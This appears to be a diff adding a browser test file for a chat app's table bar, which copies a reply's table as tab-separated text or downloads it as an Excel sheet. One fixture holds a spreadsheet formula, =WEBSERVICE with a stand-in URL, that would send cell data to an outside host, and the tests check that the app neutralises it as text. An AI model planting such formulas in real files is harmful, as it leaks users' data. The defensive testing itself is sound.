@@ -1,0 +1,221 @@
+'use strict';
+// A table of a finished reply has a small bar above it to take it along (web/app/ui/markdown.js): Copy, as
+// tab-separated text that a spreadsheet takes in as the table, and Download as Excel, the table as a sheet of its own.
+// Before, that took a selection that lost the columns, or a reply that repeated the table in a block of its own. A cell
+// that would reach outside the workbook (=WEBSERVICE(...)) is written as text, in the file and in the copy.
+// The KaTeX files are answered here from the copy the browser tests keep, and only from there (as in math.test.js).
+//   SLEUTEL_RUNNER_URL=http://127.0.0.1:18790 SLEUTEL_RUNNER_TOKEN=test node --test test/ui/table-bar.test.js
+const { test, before, after } = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('fs'), path = require('path');
+const { stack, open, done, sleep, CDN } = require('./lib');
+
+const NO_CDN = process.env.SLEUTEL_NO_CDN === '1' && 'SLEUTEL_NO_CDN=1: no library is loaded, KaTeX, marked and JSZip neither';
+const KATEX = 'https://cdnjs.cloudflare.com/ajax/libs/KaTeX/0.19.2/', KATEX_JS = KATEX + 'katex.min.js', KATEX_CSS = KATEX + 'katex.min.css';
+const FONTS = ['AMS-Regular', 'Caligraphic-Bold', 'Caligraphic-Regular', 'Fraktur-Bold', 'Fraktur-Regular', 'Main-Bold', 'Main-BoldItalic', 'Main-Italic',
+  'Main-Regular', 'Math-BoldItalic', 'Math-Italic', 'SansSerif-Bold', 'SansSerif-Italic', 'SansSerif-Regular', 'Script-Regular', 'Size1-Regular',
+  'Size2-Regular', 'Size3-Regular', 'Size4-Regular', 'Typewriter-Regular'].map(f => `fonts/KaTeX_${f}.woff2`);
+const kept = url => path.join(CDN, encodeURIComponent(url));
+// How the copy is made, through the proxy of the machine when it has one (curl reads HTTPS_PROXY).
+const SEED = `for f in katex.min.js katex.min.css ${FONTS.join(' ')}; do U=${KATEX}$f; `
+  + `curl -sSf -o "${CDN}/$(node -p 'encodeURIComponent(process.argv[1])' "$U")" "$U"; done`;
+const TYPE = { '.js': 'text/javascript', '.css': 'text/css', '.woff2': 'font/woff2' };
+async function katexFiles(route) {
+  const url = route.request().url(), body = fs.existsSync(kept(url)) ? fs.readFileSync(kept(url)) : null;
+  if (!body) return route.abort().catch(() => {});
+  await route.fulfill({ body, contentType: TYPE[path.posix.extname(new URL(url).pathname)] || 'application/octet-stream', headers: { 'access-control-allow-origin': '*' } }).catch(() => {});
+}
+
+let app, ui, page, phone = null;
+before(async () => {
+  if (NO_CDN) return;
+  const missing = [KATEX_JS, KATEX_CSS, KATEX + 'fonts/KaTeX_Main-Regular.woff2'].filter(u => !fs.existsSync(kept(u)));
+  if (missing.length) throw new Error(`KaTeX is not kept in ${CDN} (${missing.join(', ')}). Keep it with:\n${SEED}`);
+  app = await stack(); ui = await open(app); page = ui.page; await ui.use('anthropic', 'claude-haiku-5-5');
+  // After open(): the route added last is asked first, before the one of lib.js for the whole CDN.
+  await ui.ctx.route(/^https:\/\/cdnjs\.cloudflare\.com\/ajax\/libs\/KaTeX\//, katexFiles);
+});
+after(async () => { if (phone) await phone.close(); if (ui) await ui.close(); if (app) await app.stop(); await done(); });
+const it = (name, opts, fn) => test(name, { ...(fn ? opts : {}), skip: NO_CDN }, fn || opts);
+
+let n = 0;
+// Puts a chat with a question and this reply in the page of tab (ui, or the phone) as if it had been stored, and opens
+// it. Gives its id.
+const put = (text, { title = 'Table chat', on = ui } = {}) => on.sl(([id, text, title]) => {
+  const sl = window.__sl, at = Date.now();
+  sl.chats.push({ id, title, titled: true, createdAt: at, updatedAt: at, messages: [{ role: 'user', content: [{ type: 'text', text: 'question' }] },
+    { role: 'assistant', content: [{ type: 'text', text }], provider: 'anthropic', model: 'claude-haiku-5-5' }] });
+  sl.saveChats(); sl.openChat(id);
+  return id;
+}, ['tb' + (++n) + Date.now().toString(36), text, title]);
+const lastReply = (p = page) => p.locator('#thread .msg-assistant').last();
+const prose = (fn, arg, p = page) => p.locator('#thread .msg-assistant .prose').last().evaluate(fn, arg);
+async function until(see, what, ms = 15000) {
+  for (const end = Date.now() + ms; ;) { const v = await see(); if (v) return v; if (Date.now() > end) throw new Error(`waited ${ms / 1000} s for ${what}`); await sleep(100); }
+}
+const clipboard = () => page.evaluate(() => { window.__copied = []; navigator.clipboard.writeText = t => { window.__copied.push(t); return Promise.resolve(); }; });
+// Every message the toast shows from now on, in order (a message can follow the one before it within a frame).
+const toasts = () => page.evaluate(() => {
+  const t = document.getElementById('toast'); window.__toasts = [];
+  if (!window.__toastSeen) { window.__toastSeen = true; new MutationObserver(() => { const s = t.textContent; if (s && s !== window.__toasts[window.__toasts.length - 1]) window.__toasts.push(s); }).observe(t, { childList: true, characterData: true, subtree: true }); }
+});
+async function download(click) {
+  const [dl] = await Promise.all([page.waitForEvent('download', { timeout: 60000 }), click()]);
+  return { name: dl.suggestedFilename(), bytes: fs.readFileSync(await dl.path()) };
+}
+const unzip = (bytes, names) => ui.sl(async ([b64, names]) => { const z = await JSZip.loadAsync(b64, { base64: true }); return Promise.all(names.map(n => z.file(n).async('string'))); }, [bytes.toString('base64'), names]);
+// The cells of a sheet: { A1: { text } | { formula } | { number }, ... } with the style of each.
+function cellsOf(sheet) {
+  const cells = {};
+  for (const [, ref, attrs, body] of sheet.matchAll(/<c r="(\w+)"([^>]*)>(.*?)<\/c>/g)) {
+    const f = body.match(/^<f>(.*)<\/f>$/), t = body.match(/<t[^>]*>(.*)<\/t>/), v = body.match(/^<v>(.*)<\/v>$/), s = attrs.match(/ s="(\d+)"/);
+    cells[ref] = { ...(f ? { formula: f[1] } : t ? { text: t[1] } : { number: v && v[1] }), ...(s ? { s: s[1] } : {}) };
+  }
+  return cells;
+}
+// What the bars of an element hold: for each bar, its place in its box and its buttons as [words shown, aria-label, tip].
+const barsIn = root => [...root.querySelectorAll('.table-bar')].map(bar => ({
+  box: [...bar.parentElement.children].map(c => c.className), wrapped: !!bar.parentElement.querySelector(':scope > .table-wrap > table'),
+  buttons: [...bar.querySelectorAll('button')].map(b => [b.innerText.trim(), b.getAttribute('aria-label'), b.title]) }));
+
+const FENCE = '```';
+const BAR = [['Copy', 'Copy table', 'Copy the table as tab-separated text, to paste into a spreadsheet'], ['Download as Excel', null, 'Download the table as an Excel file']];
+
+it('a table in a finished reply has a bar with Copy and Download as Excel above it', async () => {
+  await put('Prices:\n\n| Fruit | Price |\n|---|---|\n| Apple | 1 |\n\nNested:\n\n<table><tr><td>outer<table><tr><td>inner</td></tr></table></td></tr></table>\n\n'
+    + `${FENCE}docx notes.docx\n# Notes\n\n| a | b |\n|---|---|\n| 1 | 2 |\n${FENCE}\n`);
+  await until(() => prose(p => p.querySelector('.doc-card')), 'the document card');
+  assert.deepEqual(await prose(barsIn), [{ box: ['table-bar', 'table-wrap'], wrapped: true, buttons: BAR }, { box: ['table-bar', 'table-wrap'], wrapped: true, buttons: BAR }],
+    'one bar above the Markdown table and one above the outer table, each before its table');
+  const reply = lastReply();
+  assert.equal(await reply.locator('.prose').getByRole('button', { name: 'Copy table', exact: true }).count(), 2);
+  assert.equal(await reply.locator('.prose').getByRole('button', { name: 'Download as Excel', exact: true }).count(), 2);
+  assert.deepEqual(await prose(p => {
+    const inner = [...p.querySelectorAll('table table')][0].parentElement;
+    return [p.querySelectorAll('.table-wrap > table').length, inner.className, inner.parentElement.nodeName, p.querySelector('.doc-card .doc-body .table-wrap').parentElement.className,
+      p.querySelectorAll('.doc-card .table-bar, .doc-card .table-box').length];
+  }), [4, 'table-wrap', 'TD', 'doc-body', 0], 'the inner table and the table of the document card are wrapped as before, without a bar');
+
+  // While a reply is still being written its tables have no bar: the next piece draws them again.
+  const drawn = await page.evaluate(async text => {
+    const { renderProse } = await import('/app/ui/markdown.js'), d = document.createElement('div');
+    renderProse(d, text, false);
+    const writing = [d.querySelectorAll('.table-bar, .table-box').length, [...d.querySelectorAll('.table-wrap')].map(w => w.parentElement === d)];
+    renderProse(d, text, true);
+    return [writing, d.querySelectorAll('.table-box > .table-bar + .table-wrap > table').length];
+  }, '| a | b |\n|---|---|\n| 1 | 2 |\n');
+  assert.deepEqual(drawn, [[0, [true]], 1]);
+});
+
+it('Copy gives the table as tab-separated text', async () => {
+  await put('A table:\n\n<table><tr><th>Item</th><th>Note</th><th>Area</th></tr>'
+    + '<tr><td>a\tb</td><td>one<br>two</td><td>$x^2$</td></tr><tr><td>say "hi"</td><td>=> cheap</td><td>=SUM(A1:A2)</td></tr></table>\n\nThat is all.');
+  await until(() => prose(p => p.querySelector('td .math .katex')), 'the formula drawn by KaTeX');
+  await clipboard();
+  const copy = lastReply().getByRole('button', { name: 'Copy table', exact: true });
+  await copy.click();
+  await until(() => page.evaluate(() => window.__copied.length), 'the copy');
+  assert.deepEqual(await page.evaluate(() => window.__copied), ['Item\tNote\tArea\n"a\tb"\t"one\ntwo"\t$x^2$\n"say ""hi"""\t\'=> cheap\t=SUM(A1:A2)']);
+  assert.deepEqual(await prose(p => { const b = p.querySelector('.table-bar button'); return [b.getAttribute('aria-label'), b.innerText.trim()]; }), ['Copied', 'Copied'], 'it says so');
+  await sleep(1700);
+  assert.deepEqual(await prose(p => { const b = p.querySelector('.table-bar button'); return [b.getAttribute('aria-label'), b.innerText.trim()]; }), ['Copy table', 'Copy'], 'and then is Copy table again');
+});
+
+// Found by hand: a cell is copied as it is shown. A table in a cell gave a run of empty lines, and text the reply hid
+// (the hidden attribute, which the sanitizer keeps) went into the spreadsheet unseen.
+it('Copy reads a cell as it is shown: each block on a line of its own, and nothing that is hidden', async () => {
+  await put('Cells:\n\n<table><tr><th>h</th><th>n</th></tr>\n<tr><td><p>a</p>\n<p>b</p></td><td>in<table><tr><td>i1</td><td>i2</td></tr><tr><td>i3</td></tr></table>out</td></tr>\n'
+    + '<tr><td><span hidden>=B1*100</span>5</td><td><ul><li>x</li><li>y</li></ul></td></tr></table>\n\nEnd.');
+  await until(() => prose(p => p.querySelector('.table-bar')), 'the bar');
+  await clipboard();
+  await lastReply().locator('.table-bar').first().getByRole('button', { name: 'Copy table', exact: true }).click();
+  await until(() => page.evaluate(() => window.__copied.length), 'the copy');
+  assert.deepEqual(await page.evaluate(() => window.__copied), ['h\tn\n"a\nb"\t"in\ni1\ni2\ni3\nout"\n5\t"x\ny"']);
+});
+
+const FRUIT = '## Fruit\n\n| Item | Q1 | Q2 | Total | Note |\n|---|---|---|---|---|\n'
+  + '| Apples | 10 | 12 | =B2+C2 | =WEBSERVICE("https://x.example/"&A2) |\n| Pears | 7 | 9 | =B3+C3 | ok |\n\n'
+  + 'And without a heading:\n\n| a | b |\n|---|---|\n| 1 | =A2*2 |\n';
+
+it('Download as Excel gives the table as a sheet named by its heading', async () => {
+  await put(FRUIT, { title: 'Fruit prices 2025' });
+  await until(() => prose(p => p.querySelectorAll('.table-bar').length === 2), 'the two bars');
+  await toasts();
+  const xlsx = await download(() => lastReply().getByRole('button', { name: 'Download as Excel', exact: true }).first().click());
+  assert.equal(xlsx.name, 'fruit-prices-2025-table-1.xlsx');
+  await until(() => page.evaluate(() => window.__toasts.includes('fruit-prices-2025-table-1.xlsx downloaded')), 'the toast');
+  assert.deepEqual(await page.evaluate(() => window.__toasts), ['Making fruit-prices-2025-table-1.xlsx…', 'fruit-prices-2025-table-1.xlsx downloaded']);
+  const [book, sheet] = await unzip(xlsx.bytes, ['xl/workbook.xml', 'xl/worksheets/sheet1.xml']);
+  assert.deepEqual([...book.matchAll(/<sheet name="([^"]*)"/g)].map(m => m[1]), ['Fruit']);
+  const cells = cellsOf(sheet);
+  assert.deepEqual([cells.A1, cells.E1], [{ text: 'Item', s: '1' }, { text: 'Note', s: '1' }], 'the header row is text, in bold');
+  assert.deepEqual([cells.B2, cells.C3, cells.D2, cells.D3], [{ number: '10' }, { number: '9' }, { formula: 'B2+C2' }, { formula: 'B3+C3' }]);
+  assert.deepEqual(cells.E2, { text: '=WEBSERVICE(&quot;https://x.example/&quot;&amp;A2)' }, 'a formula that reaches outside is text');
+  assert.equal(Object.keys(cells).length, 15, 'only the cells of the table');
+
+  await toasts();
+  const second = await download(() => lastReply().getByRole('button', { name: 'Download as Excel', exact: true }).nth(1).click());
+  assert.equal(second.name, 'fruit-prices-2025-table-2.xlsx');
+  const [book2, sheet2] = await unzip(second.bytes, ['xl/workbook.xml', 'xl/worksheets/sheet1.xml']);
+  assert.deepEqual([...book2.matchAll(/<sheet name="([^"]*)"/g)].map(m => m[1]), ['Table 2']);
+  assert.deepEqual(cellsOf(sheet2), { A1: { text: 'a', s: '1' }, B1: { text: 'b', s: '1' }, A2: { number: '1' }, B2: { formula: 'A2*2' } });
+  await until(() => page.evaluate(() => window.__toasts.includes('fruit-prices-2025-table-2.xlsx downloaded')), 'the second toast');
+});
+
+// A guard: the workbook of the whole reply already writes such a cell as text (files/cells.js), as the bar's file does.
+it('Download reply > Excel workbook writes a formula that reaches outside as text', async () => {
+  await put(FRUIT, { title: 'Fruit workbook' });
+  await until(() => prose(p => p.querySelectorAll('.table-wrap > table').length === 2), 'the reply');
+  const xlsx = await download(async () => {
+    await lastReply().locator('.msg-actions button', { hasText: 'Download reply' }).click();
+    await page.locator('.menu button').filter({ hasText: 'Excel workbook' }).first().click();
+  });
+  assert.equal(xlsx.name, 'fruit-workbook.xlsx');
+  const [sheet] = await unzip(xlsx.bytes, ['xl/worksheets/sheet1.xml']), cells = cellsOf(sheet);
+  assert.deepEqual([cells.D2, cells.E2], [{ formula: 'B2+C2' }, { text: '=WEBSERVICE(&quot;https://x.example/&quot;&amp;A2)' }]);
+});
+
+it('the bar works with the keyboard', async () => {
+  await put('See [the notes](https://example.com/notes) first.\n\n| a | b |\n|---|---|\n| 1 | 2 |\n');
+  await until(() => prose(p => p.querySelector('.table-bar')), 'the bar');
+  await clipboard();
+  await lastReply().locator('.prose a').focus();
+  const focused = () => page.evaluate(() => document.activeElement.getAttribute('aria-label') || document.activeElement.innerText.trim());
+  await page.keyboard.press('Tab'); assert.equal(await focused(), 'Copy table');
+  await page.keyboard.press('Tab'); assert.equal(await focused(), 'Download as Excel');
+  await page.keyboard.press('Shift+Tab'); assert.equal(await focused(), 'Copy table');
+  await page.keyboard.press('Enter');
+  await until(() => page.evaluate(() => window.__copied.length), 'the copy');
+  assert.deepEqual(await page.evaluate(() => window.__copied), ['a\tb\n1\t2']);
+});
+
+it('on a phone the bar shows its icons, keeps its names and stays above a wide table', async () => {
+  phone = await open(app, { viewport: { width: 390, height: 800 }, context: { hasTouch: true, isMobile: true } });
+  const p = phone.page, wide = Array.from({ length: 8 }, (_, i) => `Column number ${i + 1}`);
+  await put(`Wide:\n\n| ${wide.join(' | ')} |\n|${wide.map(() => '---').join('|')}|\n| ${wide.map((_, i) => `value ${i + 1} of the row`).join(' | ')} |\n`, { on: phone });
+  await until(() => prose(x => x.querySelector('.table-bar'), null, p), 'the bar on the phone');
+  const reply = lastReply(p).locator('.prose');
+  assert.equal(await reply.getByRole('button', { name: 'Copy table', exact: true }).count(), 1);
+  assert.equal(await reply.getByRole('button', { name: 'Download as Excel', exact: true }).count(), 1);
+  const look = () => prose(x => {
+    const bar = x.querySelector('.table-bar'), wrap = x.querySelector('.table-box > .table-wrap'), r = e => e.getBoundingClientRect();
+    return { bar: [r(bar).left, r(bar).top], above: r(bar).bottom <= r(wrap.querySelector('table')).top + 0.5, scroll: wrap.scrollLeft, wider: wrap.scrollWidth > wrap.clientWidth,
+      buttons: [...bar.querySelectorAll('button')].map(b => ({ high: r(b).height, wide: r(b).width, words: r(b.querySelector('span')).width, icon: r(b.querySelector('svg')).width })) };
+  }, null, p);
+  const first = await look();
+  assert.ok(first.wider, 'the table is wider than the reply');
+  assert.ok(first.above, 'the bar stands above the table');
+  for (const b of first.buttons) {
+    assert.ok(b.high >= 40 && b.wide >= 40, `a button is a touch target of 40 px: ${JSON.stringify(b)}`);
+    assert.ok(b.words <= 1 && b.icon > 10, `only the icon shows: ${JSON.stringify(b)}`);
+  }
+  await prose(x => { x.querySelector('.table-box > .table-wrap').scrollLeft = 300; }, null, p);
+  const scrolled = await look();
+  assert.ok(scrolled.scroll > 100, 'the table scrolled sideways');
+  assert.deepEqual(scrolled.bar, first.bar, 'and the bar did not move');
+});
+
+it('the page logged no errors', () => {
+  assert.deepEqual(ui.errors.filter(e => !/Failed to load resource/.test(e)), []);
+  if (phone) assert.deepEqual(phone.errors.filter(e => !/Failed to load resource/.test(e)), []);
+});
